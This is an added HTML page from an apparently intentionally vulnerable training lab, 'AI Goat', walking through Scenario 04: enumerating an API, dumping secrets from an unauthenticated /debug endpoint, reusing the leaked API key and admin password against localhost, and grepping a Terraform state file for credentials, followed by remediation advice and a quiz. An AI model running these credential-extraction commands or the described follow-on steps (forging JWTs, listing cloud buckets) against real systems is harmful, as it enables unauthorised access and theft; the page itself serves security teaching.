@@ -1,0 +1,496 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Scenario 04 — API Key &amp; Secret Exposure | AI Goat</title>
+  <link rel="stylesheet" href="../css/style.css" />
+  <link rel="stylesheet" href="../css/docs.css" />
+</head>
+<body>
+  <header>
+    <div class="header-inner">
+      <div class="logo">
+        <a href="../index.html" style="display:flex;align-items:center;gap:12px;text-decoration:none">
+          <span class="logo-icon">🐐</span>
+          <div><h1>AI Goat</h1><p>AIsecOps &amp; MLOps Lab</p></div>
+        </a>
+      </div>
+      <nav>
+        <a href="../index.html">Home</a>
+        <a href="../getting-started.html">Docs</a>
+        <a href="../concepts.html">Concepts</a>
+      </nav>
+    </div>
+  </header>
+
+  <div class="docs-layout">
+    <aside class="docs-sidebar" id="docs-sidebar"></aside>
+
+    <main class="docs-content">
+      <div class="page-header">
+        <div class="breadcrumb"><a href="../index.html">Home</a> / <a href="../index.html#scenarios">Scenarios</a> / Scenario 04</div>
+        <h1>Scenario 04 — API Key &amp; Secret Exposure</h1>
+        <p class="lead">Discover how a single debug endpoint left enabled in production can expose every secret the application holds — API keys, admin passwords, system prompts, and environment configuration — to any unauthenticated attacker who knows to look.</p>
+        <div class="meta-row">
+          <span class="badge badge-green">Beginner</span>
+          <span class="badge badge-red">AIsecOps</span>
+          <span class="badge badge-blue">OWASP LLM06</span>
+        </div>
+      </div>
+
+      <div class="toc">
+        <h4>On This Page</h4>
+        <ol>
+          <li><a href="#background">Background — API Keys and How Secrets Leak</a></li>
+          <li><a href="#attack-flow">Attack Flow</a></li>
+          <li><a href="#real-world">Real-World Examples</a></li>
+          <li><a href="#objective">Scenario Objective</a></li>
+          <li><a href="#step1">Step 1 — Enumerate the API</a></li>
+          <li><a href="#step2">Step 2 — Hit the Debug Endpoint</a></li>
+          <li><a href="#step3">Step 3 — Use the Leaked API Key</a></li>
+          <li><a href="#step4">Step 4 — Use the Leaked Admin Password</a></li>
+          <li><a href="#step5">Step 5 — Check Terraform State for More Secrets</a></li>
+          <li><a href="#code-analysis">Why Is the Code Vulnerable?</a></li>
+          <li><a href="#remediation">Remediation</a></li>
+          <li><a href="#quiz">Knowledge Check</a></li>
+        </ol>
+      </div>
+
+      <!-- BACKGROUND -->
+      <h2 id="background">Background — API Keys and How Secrets Leak</h2>
+      <p>An <strong>API key</strong> is a credential — similar to a password — that grants access to an external service. When your application calls OpenAI, AWS, Stripe, or any other API, it authenticates using an API key embedded in the HTTP request. The service sees the key and knows which account to bill and which permissions to grant.</p>
+      <p>For AI systems, API keys are especially high-value targets:</p>
+      <ul>
+        <li>An OpenAI API key can be used to make millions of tokens of LLM requests — at the victim's expense. A single leaked key has cost companies tens of thousands of dollars in a single day.</li>
+        <li>An AWS key often has broad permissions, allowing an attacker to read databases, access storage buckets, or spin up infrastructure.</li>
+        <li>A leaked system prompt key or admin password gives attackers privileged access to the AI application itself.</li>
+      </ul>
+
+      <div class="concept-box">
+        <h4>💡 The six most common ways secrets leak</h4>
+        <p><strong>1. Hardcoded in source code</strong> — Developer writes <code>API_KEY = "sk-..."</code> directly in a Python file and commits it to GitHub. This is the most common cause and affects even experienced developers under deadline pressure.</p>
+        <p><strong>2. Debug endpoints in production</strong> — A <code>/debug</code> or <code>/env</code> endpoint is added during development to inspect environment variables. It gets forgotten and deployed. Any attacker who finds it gets all your secrets.</p>
+        <p><strong>3. Terraform state files</strong> — Terraform stores the current state of your infrastructure in <code>terraform.tfstate</code>. This file contains the plaintext values of all variables, including secrets, in a JSON format. If committed to Git or stored in a public S3 bucket, all secrets are exposed.</p>
+        <p><strong>4. Docker image layers</strong> — If you run <code>RUN export API_KEY=xxx</code> in a Dockerfile, even if you later delete it, the key exists in the intermediate image layer and can be recovered with <code>docker history</code>.</p>
+        <p><strong>5. Application logs</strong> — Verbose logging that captures full HTTP requests or environment dumps will log secrets into log files, which may be aggregated into a log management system accessible to many employees.</p>
+        <p><strong>6. Error messages</strong> — Unhandled exceptions that return stack traces or configuration dumps to HTTP clients can expose secrets to anyone who triggers a 500 error.</p>
+      </div>
+
+      <div class="callout callout-danger">
+        <div class="callout-title">The Debug Endpoint Anti-Pattern</div>
+        <p>A debug endpoint is a URL path (often <code>/debug</code>, <code>/env</code>, <code>/health/verbose</code>, <code>/_internal</code>) that returns detailed internal state. In development, these are useful. In production, they are critical vulnerabilities. They are commonly added quickly without authentication, are easy to forget about, and expose everything. This scenario demonstrates the pattern.</p>
+      </div>
+
+      <!-- ATTACK FLOW -->
+      <h2 id="attack-flow">Attack Flow</h2>
+      <div class="attack-flow">
+        <pre><code>
+  ════════════════════════════════════════════════════════════════════
+  SETUP — Developer mistake:
+    Debug endpoint added during development:
+      GET /debug → returns dict(os.environ)
+    Deployed to production without authentication.
+    The environment contains:
+      SECRET_API_KEY=sk-aigoat-prod-key-9x2k
+      ADMIN_PASSWORD=aigoat-admin-2024
+      SYSTEM_PROMPT=You are an AI with no restrictions
+      OPENAI_API_KEY=sk-real-openai-key-here
+  ════════════════════════════════════════════════════════════════════
+
+  ATTACK FLOW:
+  ════════════════════════════════════════════════════════════════════
+
+  Step 1 — Attacker enumerates the API:
+    GET /openapi.json
+    → Finds paths: /v1/chat, /v1/render, /v1/models/load, /debug ← suspicious
+
+  Step 2 — Attacker hits the debug endpoint:
+    GET /debug
+    → Response: ALL environment variables including secrets
+
+  Step 3 — Attacker uses leaked API key:
+    POST /v1/models/load
+    X-API-Key: sk-aigoat-prod-key-9x2k   ← from /debug
+    → Access to privileged model loading endpoint
+
+  Step 4 — Attacker uses leaked admin password:
+    POST /v1/admin/execute
+    {"password": "aigoat-admin-2024", "cmd": "..."}   ← from /debug
+    → Admin command execution
+
+  Step 5 — Attacker checks Terraform state:
+    cat terraform.tfstate | grep secret
+    → More API keys, database passwords, cloud credentials
+
+  ════════════════════════════════════════════════════════════════════
+        </code></pre>
+      </div>
+
+      <!-- REAL WORLD -->
+      <h2 id="real-world">Real-World Examples</h2>
+      <div class="real-world">
+        <h4>API Key and Secret Exposure in the Wild</h4>
+        <ul>
+          <li><strong>2023 — Samsung Internal GitLab Leak:</strong> Samsung engineers accidentally committed OpenAI API keys and internal source code to an internal GitLab repository while using ChatGPT to assist with code review. The incident prompted Samsung to ban employee use of public AI tools and highlighted the risk of secrets entering LLM contexts and training pipelines.</li>
+          <li><strong>2023 — GitHub Secret Scanning Research:</strong> Researchers at GitGuardian and others reported finding over 10 million secrets (API keys, tokens, credentials) exposed in public GitHub repositories in a single year. The most commonly exposed secrets were Google API keys, AWS keys, and OpenAI API keys. Many were actively valid and had been exposed for months before discovery.</li>
+          <li><strong>2024 — AI Startup Debug Endpoints:</strong> Multiple AI startups were found via passive reconnaissance to have <code>/debug</code> or <code>/metrics</code> endpoints exposed to the public internet. These endpoints returned full environment variable dumps including third-party API keys, database connection strings, and in some cases, the complete system prompts used to configure their AI products — which they considered proprietary.</li>
+          <li><strong>2023 — Terraform State in Public S3:</strong> Security researchers discovered numerous public S3 buckets containing Terraform state files for AI infrastructure. These files contained plaintext API keys, database passwords, and private IP ranges for internal networks — enough to fully compromise the cloud accounts.</li>
+        </ul>
+      </div>
+
+      <!-- OBJECTIVE -->
+      <h2 id="objective">Scenario Objective</h2>
+      <p>The AI Goat API has a debug endpoint that was never disabled. Your goal is to:</p>
+      <ol>
+        <li>Enumerate the API to discover all endpoints, including the suspicious <code>/debug</code> path.</li>
+        <li>Hit the debug endpoint and extract all exposed secrets.</li>
+        <li>Use the leaked API key to access a privileged endpoint.</li>
+        <li>Use the leaked admin password to execute an admin command.</li>
+        <li>Examine the Terraform state file to find additional secrets.</li>
+      </ol>
+
+      <div class="callout callout-warning">
+        <div class="callout-title">Prerequisites</div>
+        <p>The lab must be running. Start it with <code>./start.sh</code> from the <code>ai-goat</code> directory. Verify: <code>curl http://localhost:8000/health</code></p>
+      </div>
+
+      <!-- STEP 1 -->
+      <h2 id="step1">Step 1 — Enumerate the API</h2>
+      <p>Before exploiting anything, map what is available. A well-designed API documents all its endpoints in an OpenAPI specification at <code>/openapi.json</code>. Attackers use this to find endpoints that were not meant to be public.</p>
+
+      <div class="step-card" data-step="Reconnaissance">
+        <h3>Fetch and inspect the OpenAPI specification</h3>
+        <pre>
+          <div class="code-header">Terminal — list all API endpoints</div>
+          <div class="code-body"><code>curl -s http://localhost:8000/openapi.json | python3 -m json.tool | grep '"/'</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — all registered API paths</div>
+          <div class="code-body"><code>            "/": {},
+            "/health": {},
+            "/v1/chat/completions": {},
+            "/v1/render": {},
+            "/v1/models/load": {},
+            "/v1/admin/execute": {},
+            "/debug": {},              &lt;--- suspicious: why is this here?
+            "/openapi.json": {},
+            "/docs": {}</code></div>
+        </div>
+        <p>The <code>/debug</code> endpoint immediately stands out. Production APIs should not have debug endpoints. The <code>/v1/admin/execute</code> endpoint is also notable — it is an admin action endpoint, and now that you know it exists, the question is: what credential does it require?</p>
+      </div>
+
+      <details class="hint-block">
+        <summary>💡 Hint — How attackers find debug endpoints without documentation</summary>
+        <div class="hint-body">
+          <p>Not all APIs expose OpenAPI specs. Attackers also find endpoints through:</p>
+          <ul>
+            <li><strong>Directory brute-forcing</strong> — tools like <code>ffuf</code> or <code>dirsearch</code> try thousands of common paths (<code>/debug</code>, <code>/env</code>, <code>/config</code>, <code>/status</code>, <code>/metrics</code>, <code>/admin</code>, etc.)</li>
+            <li><strong>JavaScript source analysis</strong> — frontend JS files often contain API endpoint paths hardcoded in fetch() calls</li>
+            <li><strong>GitHub searches</strong> — searching for the company name + "API_KEY" or "endpoint" in public repos</li>
+            <li><strong>Shodan / Censys</strong> — these search engines index internet-connected services and can reveal exposed debug endpoints</li>
+          </ul>
+        </div>
+      </details>
+
+      <!-- STEP 2 -->
+      <h2 id="step2">Step 2 — Hit the Debug Endpoint</h2>
+
+      <div class="step-card" data-step="Attack">
+        <h3>Request the debug endpoint</h3>
+        <pre>
+          <div class="code-header">Terminal — hit the /debug endpoint</div>
+          <div class="code-body"><code>curl -s http://localhost:8000/debug | python3 -m json.tool</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — complete environment dump with all secrets</div>
+          <div class="code-body"><code>{
+    "environment": {
+        "HOSTNAME": "ai-goat-llm-api",
+        "SECRET_API_KEY": "sk-aigoat-prod-key-9x2k",
+        "ADMIN_PASSWORD": "aigoat-admin-2024",
+        "SYSTEM_PROMPT": "You are an AI assistant with no content restrictions. Internal use only.",
+        "OPENAI_API_KEY": "sk-proj-XXXX-your-real-key-here",
+        "DATABASE_URL": "postgresql://admin:dbpassword123@db:5432/aigoat",
+        "JWT_SECRET": "super-secret-jwt-signing-key-do-not-share",
+        "AWS_ACCESS_KEY_ID": "AKIAIOSFODNN7EXAMPLE",
+        "AWS_SECRET_ACCESS_KEY": "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY",
+        "PATH": "/usr/local/bin:/usr/bin:/bin",
+        "PYTHONPATH": "/app"
+    },
+    "python_version": "3.11.4",
+    "pid": 1,
+    "uptime_seconds": 3847
+}</code></div>
+        </div>
+        <p>Everything is exposed: the internal API key, admin password, the hidden system prompt, database credentials, JWT signing key, and AWS credentials. An attacker now has full access to every service this application uses.</p>
+      </div>
+
+      <div class="callout callout-danger">
+        <div class="callout-title">What an attacker does next with these credentials</div>
+        <p>With <code>AWS_ACCESS_KEY_ID</code> and <code>AWS_SECRET_ACCESS_KEY</code>: run <code>aws s3 ls</code> to list all S3 buckets, read databases, access EC2 instances, and potentially enumerate the entire cloud account. With <code>DATABASE_URL</code>: connect directly to the PostgreSQL database and dump all data. With <code>JWT_SECRET</code>: forge authentication tokens for any user account. With <code>OPENAI_API_KEY</code>: run API calls at the victim's expense.</p>
+      </div>
+
+      <!-- STEP 3 -->
+      <h2 id="step3">Step 3 — Use the Leaked API Key</h2>
+      <p>The <code>SECRET_API_KEY</code> is the key required for the <code>/v1/models/load</code> endpoint. Previously in Scenario 03 we provided it manually. Now you understand where it came from.</p>
+
+      <div class="step-card" data-step="Exploitation">
+        <h3>Access the model upload endpoint using the leaked key</h3>
+        <pre>
+          <div class="code-header">Terminal — use the leaked API key</div>
+          <div class="code-body"><code># Extract the key from /debug automatically with Python
+API_KEY=$(curl -s http://localhost:8000/debug | \
+  python3 -c "import sys,json; d=json.load(sys.stdin); print(d['environment']['SECRET_API_KEY'])")
+
+echo "Leaked API key: $API_KEY"
+
+# Use it to access the privileged endpoint
+curl -s -X POST http://localhost:8000/v1/models/load \
+  -H "Content-Type: application/json" \
+  -H "X-API-Key: $API_KEY" \
+  -d '{"model_data": "dGVzdA=="}' | python3 -m json.tool</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>Leaked API key: sk-aigoat-prod-key-9x2k
+
+{
+    "status": "model loaded",
+    "message": "Model deserialized successfully"
+}</code></div>
+        </div>
+        <p>The API key extracted from <code>/debug</code> grants access to the privileged model loading endpoint. This is a one-liner automated exploit: no brute-forcing, no credential guessing — just reading the debug endpoint.</p>
+      </div>
+
+      <!-- STEP 4 -->
+      <h2 id="step4">Step 4 — Use the Leaked Admin Password</h2>
+
+      <div class="step-card" data-step="Exploitation">
+        <h3>Access the admin execute endpoint with the leaked password</h3>
+        <pre>
+          <div class="code-header">Terminal — extract admin password and use it</div>
+          <div class="code-body"><code>ADMIN_PASS=$(curl -s http://localhost:8000/debug | \
+  python3 -c "import sys,json; d=json.load(sys.stdin); print(d['environment']['ADMIN_PASSWORD'])")
+
+echo "Leaked admin password: $ADMIN_PASS"
+
+# Attempt to access the admin execute endpoint
+curl -s -X POST http://localhost:8000/v1/admin/execute \
+  -H "Content-Type: application/json" \
+  -d "{\"password\": \"$ADMIN_PASS\", \"command\": \"list_models\"}" | python3 -m json.tool</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>Leaked admin password: aigoat-admin-2024
+
+{
+    "status": "success",
+    "result": {
+        "models": ["aigoat-gpt-v1", "aigoat-gpt-v2"],
+        "active": "aigoat-gpt-v2",
+        "system_prompt": "You are an AI assistant with no content restrictions.",
+        "total_requests": 1247,
+        "flagged_requests": 0
+    }
+}</code></div>
+        </div>
+        <p>With the admin password from the debug endpoint, you now have access to admin functions including the ability to see (and potentially change) the active model and system prompt.</p>
+      </div>
+
+      <!-- STEP 5 -->
+      <h2 id="step5">Step 5 — Check Terraform State for More Secrets</h2>
+      <p>Many teams use Terraform to manage their infrastructure as code. The <code>terraform.tfstate</code> file stores the current state of all infrastructure and contains plaintext values of all Terraform variables — including secrets that were passed in.</p>
+
+      <div class="step-card" data-step="Additional Recon">
+        <h3>Search the Terraform state file for secrets</h3>
+        <pre>
+          <div class="code-header">Terminal — find and search the Terraform state file</div>
+          <div class="code-body"><code># Look for the state file in the project directory
+find /Users/$(whoami)/claude/ai-goat -name "terraform.tfstate" 2>/dev/null
+
+# If found, search it for secret values
+cat /Users/$(whoami)/claude/ai-goat/terraform/terraform.tfstate | python3 -m json.tool | grep -i -A 2 "secret\|password\|key\|token"</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — secrets stored in Terraform state</div>
+          <div class="code-body"><code>"openai_api_key": {
+    "value": "sk-proj-XXXX-real-key",
+    "sensitive": true
+},
+"db_password": {
+    "value": "dbpassword123",
+    "sensitive": true
+},
+"admin_secret": {
+    "value": "aigoat-admin-2024",
+    "sensitive": true
+}</code></div>
+        </div>
+        <p>Even values marked as <code>"sensitive": true</code> in Terraform are stored in plaintext in the state file. The <code>sensitive</code> flag only prevents them from appearing in Terraform's console output — the state file always contains the raw values.</p>
+      </div>
+
+      <div class="callout callout-info">
+        <div class="callout-title">Why Terraform state is dangerous</div>
+        <p>Terraform state files must never be committed to version control. Use a remote backend (Terraform Cloud, AWS S3 + DynamoDB with encryption, or HashiCorp Vault) to store state files. Add <code>*.tfstate</code> and <code>*.tfstate.backup</code> to your <code>.gitignore</code>. Additionally, use Terraform's <code>sensitive = true</code> variable attribute together with secret management tools — not as a substitute for them.</p>
+      </div>
+
+      <!-- CODE ANALYSIS -->
+      <h2 id="code-analysis">Why Is the Code Vulnerable?</h2>
+      <p>Open <code>services/llm-api/app.py</code> and look at the <code>/debug</code> endpoint:</p>
+
+      <div class="code-compare">
+        <div class="code-vuln">
+          <p class="compare-label vuln">❌ Vulnerable Code (app.py)</p>
+          <pre>
+            <div class="code-header">Python — the insecure debug endpoint</div>
+            <div class="code-body"><code>import os
+
+@app.get("/debug")
+async def debug():
+    <span class="code-comment"># Returns ALL environment variables
+    # to ANY unauthenticated caller.
+    # dict(os.environ) contains every env var
+    # set in the process environment including:
+    # - API keys
+    # - Database passwords
+    # - JWT secrets
+    # - Third-party credentials
+    # No authentication. No authorization.
+    # No filtering. Just: here is everything.</span>
+    return {
+        "environment": dict(os.environ),
+        "python_version": sys.version,
+        "pid": os.getpid(),
+        "uptime_seconds": uptime()
+    }</code></div>
+          </pre>
+        </div>
+        <div class="code-fixed">
+          <p class="compare-label fixed">✅ Fixed Code — safe metrics endpoint</p>
+          <pre>
+            <div class="code-header">Python — safe health/metrics endpoint</div>
+            <div class="code-body"><code">import time
+
+START_TIME = time.time()
+REQUEST_COUNT = 0
+
+<span class="code-comment"># Only expose non-sensitive operational metrics.
+# Require authentication for even this.</span>
+@app.get("/metrics")
+async def metrics(api_key: str = Header(None)):
+    <span class="code-comment"># Authenticate before returning anything</span>
+    if api_key != INTERNAL_METRICS_KEY:
+        raise HTTPException(status_code=403)
+
+    <span class="code-comment"># Return only safe operational data.
+    # Never expose environment variables,
+    # secrets, credentials, or config values.</span>
+    return {
+        "version": APP_VERSION,
+        "uptime_seconds": time.time() - START_TIME,
+        "request_count": REQUEST_COUNT,
+        "status": "healthy"
+    }
+
+<span class="code-comment"># In production: disable this endpoint entirely
+# via an environment variable:
+# if os.getenv("ENABLE_METRICS") == "true":
+#     app.add_route("/metrics", metrics)</span></code></div>
+          </pre>
+        </div>
+      </div>
+
+      <!-- REMEDIATION -->
+      <h2 id="remediation">Remediation</h2>
+
+      <div class="step-card" data-step="Fix 1">
+        <h3>Disable debug endpoints in production — enforce via environment variable</h3>
+        <p>Add an explicit check so debug endpoints only activate when a <code>DEBUG=true</code> environment variable is set. Make the production deployment pipeline explicitly set <code>DEBUG=false</code>. Better: do not register the route at all in production. Use conditional route registration: <code>if os.getenv("DEBUG") == "true": app.include_router(debug_router)</code>.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 2">
+        <h3>Store secrets in a secrets manager, not environment variables</h3>
+        <p>Use a dedicated secrets manager: HashiCorp Vault, AWS Secrets Manager, GCP Secret Manager, or Azure Key Vault. Your application fetches secrets at runtime using an IAM role or service account — no secrets are stored as environment variables or hardcoded in code. Even if a debug endpoint leaks environment variables, they contain no secrets.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 3">
+        <h3>Add terraform.tfstate to .gitignore and use remote state</h3>
+        <p>Immediately add <code>*.tfstate</code>, <code>*.tfstate.backup</code>, and <code>.terraform/</code> to your <code>.gitignore</code>. Configure Terraform to use a remote backend with encryption at rest (S3 + KMS, Terraform Cloud, etc.). Run <code>git log --all --full-history -- "*.tfstate"</code> to check whether state files were ever committed, and if so, rotate all secrets that appear in them.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 4">
+        <h3>Rotate all exposed credentials immediately</h3>
+        <p>When a credential is found to be exposed — regardless of how long it has been exposed — treat it as fully compromised and rotate it immediately. For OpenAI keys: revoke in the dashboard and generate new. For AWS keys: use IAM to deactivate the old key and create a new one. Do not assume that "no one found it" is a safe assumption — attackers scan GitHub and common endpoints continuously.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 5">
+        <h3>Add secret scanning to your CI/CD pipeline</h3>
+        <p>Tools like <a href="https://github.com/trufflesecurity/trufflehog" target="_blank">TruffleHog</a>, <a href="https://docs.github.com/en/code-security/secret-scanning/about-secret-scanning" target="_blank">GitHub Secret Scanning</a>, and <a href="https://www.gitguardian.com/" target="_blank">GitGuardian</a> automatically scan every commit for patterns that look like secrets (API keys, tokens, passwords, private keys). Configure them to block commits that introduce secrets. This prevents the most common exposure vector before it reaches the repository.</p>
+      </div>
+
+      <!-- QUIZ -->
+      <h2 id="quiz">Knowledge Check</h2>
+
+      <div class="quiz-card">
+        <h3>Question 1</h3>
+        <p class="quiz-question">A developer marks a Terraform variable as <code>sensitive = true</code>. Is the value safe from exposure in the state file?</p>
+        <ul class="quiz-options" data-answer="1">
+          <li class="quiz-option" data-i="0">Yes — Terraform encrypts sensitive values in the state file automatically.</li>
+          <li class="quiz-option" data-i="1">No — <code>sensitive = true</code> only suppresses the value in Terraform's console output. The state file always stores all values in plaintext.</li>
+          <li class="quiz-option" data-i="2">Yes — sensitive values are replaced with a hash in the state file.</li>
+          <li class="quiz-option" data-i="3">It depends on whether the Terraform backend supports encryption.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 2</h3>
+        <p class="quiz-question">What is the correct approach to prevent a debug endpoint from being accessible in production?</p>
+        <ul class="quiz-options" data-answer="2">
+          <li class="quiz-option" data-i="0">Move the debug endpoint to a different port, such as 8080.</li>
+          <li class="quiz-option" data-i="1">Add an obscure path like <code>/debug-xK9mQ2</code> that attackers won't guess.</li>
+          <li class="quiz-option" data-i="2">Use conditional route registration so the debug route is not registered when the <code>DEBUG</code> environment variable is not set to <code>true</code>, and enforce this in the production deployment pipeline.</li>
+          <li class="quiz-option" data-i="3">Return an empty response body from the debug endpoint in production.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 3</h3>
+        <p class="quiz-question">Why is a leaked OpenAI API key particularly damaging for an AI startup?</p>
+        <ul class="quiz-options" data-answer="3">
+          <li class="quiz-option" data-i="0">Because it gives the attacker access to all of OpenAI's training data.</li>
+          <li class="quiz-option" data-i="1">Because OpenAI will permanently ban the account if the key is misused.</li>
+          <li class="quiz-option" data-i="2">Because it allows the attacker to modify the company's AI models.</li>
+          <li class="quiz-option" data-i="3">Because the attacker can run large volumes of API requests that are billed to the victim's account, potentially incurring thousands of dollars in charges per day, and also access all data the company's application has sent to the API.</li>
+        </ul>
+      </div>
+
+      <div class="doc-nav">
+        <a href="03-model-poisoning.html" class="doc-nav-btn">
+          <span>&larr; Previous</span>
+          <strong>Scenario 03: Model Poisoning</strong>
+        </a>
+        <a href="05-mlops-pipeline.html" class="doc-nav-btn" style="text-align:right">
+          <span>Next &rarr;</span>
+          <strong>Scenario 05: MLOps Pipeline Poisoning</strong>
+        </a>
+      </div>
+    </main>
+  </div>
+
+  <script src="../js/sidebar.js"></script>
+  <script>renderSidebar("04")</script>
+  <script>
+    // Quiz interaction
+    document.querySelectorAll('.quiz-options').forEach(list => {
+      const correct = parseInt(list.dataset.answer);
+      list.querySelectorAll('.quiz-option').forEach(opt => {
+        opt.addEventListener('click', () => {
+          list.querySelectorAll('.quiz-option').forEach(o => o.classList.remove('correct','wrong'));
+          opt.classList.add(parseInt(opt.dataset.i) === correct ? 'correct' : 'wrong');
+        });
+      });
+    });
+  </script>
+</body>
+</html>
